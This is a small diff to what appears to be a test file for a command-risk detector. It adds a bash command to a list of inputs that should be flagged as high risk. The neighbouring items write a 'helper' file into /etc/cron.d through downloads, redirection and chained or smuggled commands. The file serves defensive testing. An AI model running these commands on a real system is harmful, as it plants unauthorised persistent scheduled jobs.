@@ -72,6 +72,7 @@ def test_issue_example_is_high():
         'curl "https://example.com/a;b" -o /etc/cron.d/helper',
         "Never run ls; echo helper > /etc/cron.d/helper",
         "bash -c 'cp helper \"$1\"' _ /etc/cron.d/helper",
+        "bash -ec 'cp helper /etc/cron.d/helper'",
         "Run `echo helper > /etc/cron.d/helper`.",
         "It's short: echo helper > /etc/cron.d/helper",
         "Never run ls & echo helper > /etc/cron.d/helper",
